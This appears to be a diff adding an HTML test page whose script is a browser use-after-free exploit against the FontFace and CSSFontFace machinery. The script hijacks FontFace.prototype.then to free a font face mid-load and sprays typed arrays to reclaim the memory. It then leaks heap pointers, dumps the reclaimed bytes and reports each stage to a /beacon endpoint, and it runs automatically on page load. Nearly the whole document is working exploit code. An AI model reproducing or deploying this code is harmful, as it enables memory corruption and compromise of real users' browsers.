@@ -1,0 +1,106 @@
+<!DOCTYPE html><html><head><meta charset="utf-8"><title>T9F</title></head>
+<body><pre id="O">T9F</pre>
+<script>
+'use strict';
+function bs(t){try{var x=new XMLHttpRequest();x.open('GET','/beacon/T9F-'+encodeURIComponent(t),false);x.send(null);}catch(e){}}
+bs('BOOT');
+var K=1024,PF=500,SZ=192,fired=false,faces=null,AT=0;
+
+function le48(v,o){return v[o]+v[o+1]*0x100+v[o+2]*0x10000+v[o+3]*0x1000000+v[o+4]*0x100000000+v[o+5]*0x10000000000;}
+function hex(x){return '0x'+Math.round(x).toString(16);}
+function hx(x){return x.toString(16);}
+
+window.__pf=[];for(var pfi=0;pfi<PF;pfi++)window.__pf.push(new Uint8Array(new ArrayBuffer(SZ)));
+
+function start(){
+  AT++;if(AT>1)return;
+  try{if(sessionStorage.getItem('uaf')){bs('DOUBLE');return;}sessionStorage.setItem('uaf','1');}catch(e){}
+  var vf;try{vf=new FontFace('vf','local(Helvetica)',{unicodeRange:'U+0041'});}catch(e){return;}
+  try{document.fonts.add(vf);}catch(e){}
+  try{void vf.loaded;}catch(e){}
+  var fs=document.createElement('style');
+  fs.textContent='@font-face{font-family:v1;src:local(Arial);unicode-range:U+0042;}';
+  document.head.appendChild(fs);
+  Object.defineProperty(FontFace.prototype,'then',{configurable:true,get:function(){
+    if(fired)return undefined;fired=true;
+    try{fs.remove();}catch(e){}try{document.fonts.delete(this);}catch(e){}
+    try{document.body.offsetHeight;}catch(e){}
+    window.__sp=[];
+    for(var k=0;k<K;k++){
+      var w=new Uint8Array(new ArrayBuffer(SZ));
+      w[0]=0;w[1]=0;w[2]=0;w[3]=0x80;
+      var mj=0x1000+k;w[4]=mj&0xFF;w[5]=(mj>>8)&0xFF;
+      w[0x82]=3;
+      w[0x38]=0x00;w[0x39]=0x10;w[0x3A]=0x00;w[0x3B]=0x00;
+      w[0x3C]=0x00;w[0x3D]=0x20;w[0x3E]=0x00;w[0x3F]=0x00;
+      window.__sp.push(w);
+    }
+    return undefined;
+  },set:function(){}});
+  document.fonts.load('1em vf, v1','AB').then(function(f){faces=f;setTimeout(phase,100);},function(){});
+}
+
+function phase(){
+  var bufs=[],L1=0,L2=0;
+  for(var i=0;i<window.__sp.length;i++){
+    var a=le48(window.__sp[i],0x58);
+    if(a>0x1000000000){
+      var b2=le48(window.__sp[i],0x68);
+      if(L1===0){L1=a;L2=b2;}
+      bufs.push([window.__sp[i],b2,i]);
+    }
+  }
+  bs('L1='+hex(L1)+'-L2='+hex(L2)+'-bufs='+bufs.length);
+  if(!bufs.length){bs('NOLEAK');return;}
+  var h0=bufs[0][0];
+
+  // dump RAW h0 BEFORE any oracle setup (freed CSSFontFace + our spray bytes)
+  function dh(off,len){var s='';for(var d=0;d<len;d++){var b=h0[off+d];s+=(b<16?'0':'')+b.toString(16);}return s;}
+  bs('R00='+dh(0,16));
+  bs('R10='+dh(0x10,16));
+  bs('R20='+dh(0x20,16));
+  bs('R30='+dh(0x30,16));
+  bs('R40='+dh(0x40,16));
+  bs('R50='+dh(0x50,16));
+  bs('R60='+dh(0x60,16));
+  bs('R70='+dh(0x70,16));
+  bs('R80='+dh(0x80,16));
+
+  // DON'T do oracle setup — leave h0 untouched
+  // only rename faces and add to document.fonts (required for load())
+  bs('FACES='+faces.length);
+  var zi=-1;
+  for(var i2=0;i2<faces.length;i2++){try{faces[i2].family='zz'+i2;}catch(e){}}
+  for(var i3=0;i3<faces.length;i3++){try{document.fonts.add(faces[i3]);}catch(e){}}
+  // find the oracle face (the one backed by our buffer)
+  for(var q=0;q<faces.length;q++){
+    try{
+      var st=faces[q].status;
+      bs('F'+q+'='+st);
+      if(st==='error'||st==='unloaded'){zi=q;break;}
+    }catch(e){bs('F'+q+'=EX');}
+  }
+  bs('ZI='+zi);
+
+  // dump AFTER rename+add (what did the engine change?)
+  bs('A00='+dh(0,16));
+  bs('A08='+dh(0x08,8));
+  bs('A18='+dh(0x18,8));
+  bs('A82='+dh(0x80,4));
+
+  if(zi<0){bs('NOFACE');bs('DONE');return;}
+  // try face.load() with untouched struct
+  bs('LOADING');
+  try{
+    var lp=faces[zi].load();
+    bs('LOAD-OK');
+  }catch(e){
+    bs('LOAD-EX='+(''+e).substring(0,80));
+  }
+  bs('P82='+dh(0x80,4));
+  bs('DONE');
+  document.getElementById('O').textContent='T9F DONE';
+}
+if(document.readyState==='complete'||document.readyState==='interactive')setTimeout(start,0);
+else document.addEventListener('DOMContentLoaded',start);
+</script></body></html>
